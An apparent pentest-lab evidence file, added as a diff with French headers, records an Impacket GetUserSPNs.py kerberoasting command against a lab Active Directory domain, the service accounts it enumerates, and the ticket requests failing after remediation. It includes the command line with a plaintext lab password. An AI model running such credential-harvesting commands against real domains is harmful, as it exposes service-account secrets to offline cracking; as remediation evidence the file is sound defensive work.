@@ -1,0 +1,27 @@
+# Preuve      : 02-getuserspns-tickets
+# Date (UTC)  : 2026-12-29T00:38:36Z
+# Etat du lab : 30-corrige
+# Machine     : ip-10-10-10-100 / 10.10.10.100
+# Commande    : GetUserSPNs.py pfa.local/j.martin:Str0ng-Lab-P@ssw0rd-2026! -dc-ip 10.10.10.10 -request -outputfile /home/ubuntu/evidence/04-kerberoasting/tgs.hash
+# --- debut de la sortie brute, non editee ---
+Impacket v0.13.1 - Copyright Fortra, LLC and its affiliated companies 
+
+ServicePrincipalName          Name        MemberOf                                                  PasswordLastSet             LastLogon                   Delegation 
+----------------------------  ----------  --------------------------------------------------------  --------------------------  --------------------------  ----------
+MSSQLSvc/dc01.pfa.local       svc_sql                                                               2026-12-29 00:06:16.667396  <never>                                
+MSSQLSvc/dc01.pfa.local:1433  svc_sql                                                               2026-12-29 00:06:16.667396  <never>                                
+HTTP/intranet                 svc_web                                                               2026-12-29 00:06:16.750844  2026-12-28 23:16:42.672662             
+HTTP/intranet.pfa.local       svc_web                                                               2026-12-29 00:06:16.750844  2026-12-28 23:16:42.672662             
+CIFS/backup.pfa.local         svc_backup  CN=GG_Backup_Operators,OU=Groupes,OU=PFA,DC=pfa,DC=local  2026-12-29 00:06:16.826501  <never>                                
+HOST/files.pfa.local          svc_share                                                             2026-12-29 00:06:46.126037  <never>                                
+CIFS/files.pfa.local          svc_share                                                             2026-12-29 00:06:46.126037  <never>                                
+
+
+
+[-] CCache file is not found. Skipping...
+[-] Principal: pfa.local\svc_sql - Kerberos SessionError: KDC_ERR_ETYPE_NOSUPP(KDC has no support for encryption type)
+[-] Principal: pfa.local\svc_web - Kerberos SessionError: KDC_ERR_ETYPE_NOSUPP(KDC has no support for encryption type)
+[-] Principal: pfa.local\svc_backup - Kerberos SessionError: KDC_ERR_ETYPE_NOSUPP(KDC has no support for encryption type)
+[-] Principal: pfa.local\svc_share - Kerberos SessionError: KDC_ERR_ETYPE_NOSUPP(KDC has no support for encryption type)
+# --- fin de la sortie brute ---
+# Code de retour : 0
